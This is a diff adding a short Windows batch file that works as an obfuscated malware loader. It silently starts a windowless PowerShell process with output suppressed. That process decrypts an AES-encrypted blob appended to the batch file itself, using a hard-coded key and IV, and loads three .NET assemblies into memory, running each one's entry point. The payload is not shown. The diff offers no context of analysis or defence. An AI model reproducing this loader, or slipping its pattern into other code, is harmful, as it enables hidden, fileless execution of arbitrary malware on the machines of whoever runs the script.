@@ -1,0 +1,6 @@
+@echo off
+setlocal
+set "_PTtuYwK6eg=%~f0"
+set "_zs77Eh4S=[Console]::SetOut([IO.TextWriter]::Null);[Console]::SetError([IO.TextWriter]::Null);$XaB=[IO.File]::ReadAllBytes($env:_PTtuYwK6eg);$yEZ=[Security.Cryptography.Aes]::Create();$yEZ.Key=[byte[]]@(0x80,0x4b,0x96,0x6c,0x6e,0xf3,0xc8,0x98,0xf1,0x00,0x48,0x75,0x61,0x1e,0xe6,0xe6,0x7b,0x2f,0xce,0xe0,0xaa,0xee,0xbf,0xc7,0x84,0xe0,0x02,0x65,0x63,0x51,0xa0,0xe4);$yEZ.IV=[byte[]]@(0x4c,0xd9,0xb2,0x29,0x20,0x1b,0xac,0xbe,0x5e,0xe7,0xa2,0xe9,0x81,0x9f,0x8f,0xfd);$JZR=$yEZ.CreateDecryptor().TransformFinalBlock($XaB,1267,$XaB.Length-1267);$Nzu=0;$q4s=[AppDomain]::CurrentDomain;foreach($XBJ in 1..3){$VsJ=[BitConverter]::ToInt32($JZR,$Nzu);$Nzu+=4;$Sfi=[byte[]]::new($VsJ);[Array]::Copy($JZR,$Nzu,$Sfi,0,$VsJ);$Nzu+=$VsJ;$sQL=$q4s.GetType().GetMethod('Load',[type[]]@([byte[]])).Invoke($q4s,@(,$Sfi));$UQ5=$sQL.GetType('a.Program');$hAc=$UQ5.GetMethod('Main',[type[]]@([string[]]));$hAc.Invoke($null,@(,[string[]]@()))}"
+powershell -NoProfile -Command "$CPt=New-Object System.Diagnostics.ProcessStartInfo;$CPt.FileName='powershell';$CPt.Arguments='-NoProfile -Command '+[char]34+$env:_zs77Eh4S+[char]34;$CPt.UseShellExecute=$false;$CPt.CreateNoWindow=$true;[void][System.Diagnostics.Process]::Start($CPt)"
+exit /b
